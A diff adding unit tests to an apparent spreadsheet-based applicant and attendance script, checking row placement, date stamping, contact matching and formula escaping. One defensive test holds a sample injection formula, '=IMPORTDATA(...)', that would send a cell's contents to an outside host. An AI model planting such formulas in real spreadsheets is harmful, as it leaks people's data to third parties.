@@ -147,3 +147,54 @@ test('registration unknown person', () => {
   g.onRegistrationEdit(mkEdit(w, 'Inscripciones', 2, 7));
   assert.strictEqual(b.sheets.Asistencia.rows.length, 1);
 });
+
+/* ---------------- Final review fixes ---------------- */
+
+test('new row lands after last name with checkbox FALSE below', () => {
+  const filler = Array.from({ length: 20 }, () => row({ 'En el grupo': false }));
+  const b = base([row({ Nombre: 'Ana', Correo: 'ana@x.com' }), ...filler]);
+  const res = gs.upsertApplicant_(b, { name: 'Beto', email: 'beto@x.com', note: 'n' });
+  assert.strictEqual(res.row, 3);
+  assert.strictEqual(b.sheets.Aspirantes.rows[2][H('Nombre')], 'Beto');
+  assert.strictEqual(b.sheets.Aspirantes.rows.length, 22);
+});
+
+test('formula-looking text is written as text', () => {
+  const evil = '=IMPORTDATA("https://x.tld/?"&A1)';
+  const { b, w, g } = world(
+    [row({ Nombre: evil, Correo: 'e@x.com' })],
+    [[new Date(), 'ACT-1', 'X', evil, 'e@x.com', '', 'Sí', '']]);
+  g.onRegistrationEdit(mkEdit(w, 'Inscripciones', 2, 7));
+  assert.strictEqual(b.sheets.Asistencia.rows[1][1], "'" + evil);
+  const b2 = base();
+  gs.upsertApplicant_(b2, { name: '+cosa', email: 'c@x.com', note: '=nota' });
+  const r = b2.sheets.Aspirantes.rows[1];
+  assert.strictEqual(r[H('Nombre')], "'+cosa");
+  assert.ok(!/^[=+\-@]/.test(String(r[H('Notas')])));
+});
+
+test('onBaseEdit stamps Fecha de contacto on hand-added row', () => {
+  const old = new Date(2026, 0, 1);
+  const { b, g } = world([row({ Nombre: 'Vieja', 'Fecha de contacto': old }), row({ Nombre: 'A mano' })]);
+  g.onBaseEdit(mkEdit(b, 'Aspirantes', 2, H('Nombre') + 1, 2, 1));
+  const r = b.sheets.Aspirantes.rows;
+  assert.strictEqual(r[1][H('Fecha de contacto')], old);
+  assert.ok(isToday(r[2][H('Fecha de contacto')]));
+});
+
+test('exact email wins over an earlier phone match', () => {
+  const b = base([
+    row({ Nombre: 'Hermana', Correo: 'h1@x.com', Teléfono: '0991112223' }),
+    row({ Nombre: 'Hermano', Correo: 'h2@x.com', Teléfono: '0995556667' }),
+  ]);
+  const hit = gs.findApplicant_(b, { email: 'h2@x.com', phone: '0991112223' });
+  assert.strictEqual(hit.row, 3);
+  assert.strictEqual(hit.name, 'Hermano');
+});
+
+test('phone matches when the stored row has no email', () => {
+  const b = base([row({ Nombre: 'Sin correo', Teléfono: '991234567' })]);
+  const hit = gs.findApplicant_(b, { email: 'nuevo@x.com', phone: '0991234567' });
+  assert.ok(hit);
+  assert.strictEqual(hit.row, 2);
+});
